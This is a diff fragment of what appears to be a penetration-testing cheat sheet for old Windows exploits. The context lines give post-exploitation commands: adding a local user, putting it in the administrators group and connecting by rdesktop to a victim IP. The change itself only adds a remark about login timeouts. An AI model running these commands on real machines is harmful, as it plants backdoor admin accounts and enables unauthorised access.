@@ -26,7 +26,7 @@ Exploit
 * shell
 * C:\WINNT\system32>net user newuser newpass /add
 * C:\WINNT\system32>net localgroup administrators newuser /add
-* rdesktop -u newuser -p newpass victim_ip
+* rdesktop -u newuser -p newpass victim_ip <=========== May need to run this to open a dummy RDP if LoginError timeout
 
 ## ms09-050 - cve2009-3103 - For Windows
 * search ms09-050
